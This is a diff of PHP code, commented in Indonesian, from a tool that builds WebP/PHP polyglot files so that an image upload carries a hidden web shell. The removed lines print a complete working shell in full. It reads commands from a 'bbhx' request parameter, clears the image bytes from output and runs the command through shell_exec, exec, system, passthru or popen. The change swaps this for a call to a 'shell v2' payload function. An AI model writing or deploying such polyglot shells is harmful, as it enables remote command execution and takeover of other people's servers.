@@ -48,25 +48,9 @@ function ap_webp_b64() {
     return 'UklGRjwAAABXRUJQVlA4IDAAAADQAQCdASoBAAEAAUAmJaACdLoB+AADsAD+8ut//NgVzXPv9//S4P0uD9Lg/9KQAAA=';
 }
 
-/** Shell PHP buat nempel di ekor polyglot (gaya shell_code() + ob_clean biar prefix webp-nya kebuang). */
+/** Shell PHP buat nempel di ekor polyglot (pakai payload bbhx shell v2; ob_clean di awal buang prefix webp-nya). */
 function ap_tail_code() {
-    return <<<'PHP'
-<?php
-if (isset($_GET['bbhx']) || isset($_POST['bbhx'])) {
-    while (ob_get_level() > 0) { ob_end_clean(); }
-    $cmd = isset($_GET['bbhx']) ? $_GET['bbhx'] : $_POST['bbhx'];
-    header('Content-Type: text/plain; charset=utf-8');
-    $out = null;
-    if (function_exists('shell_exec')) { $out = @shell_exec($cmd . ' 2>&1'); }
-    if ($out === null && function_exists('exec')) { $o = []; @exec($cmd . ' 2>&1', $o); $out = implode("\n", $o); }
-    if ($out === null && function_exists('system')) { ob_start(); @system($cmd . ' 2>&1'); $out = (string) ob_get_clean(); }
-    if ($out === null && function_exists('passthru')) { ob_start(); @passthru($cmd . ' 2>&1'); $out = (string) ob_get_clean(); }
-    if ($out === null && function_exists('popen')) { $fh = @popen($cmd . ' 2>&1', 'r'); if ($fh) { $out = ''; while (!feof($fh)) { $out .= (string) fread($fh, 4096); } pclose($fh); } }
-    if ($out === null || $out === false) $out = '[bbhx] semua exec function disabled';
-    echo $out;
-    exit;
-}
-PHP . "\n?>\n";
+    return shell_code() . "\n?>\n";
 }
 
 /** Isi polyglot: byte WebP + tail PHP. */
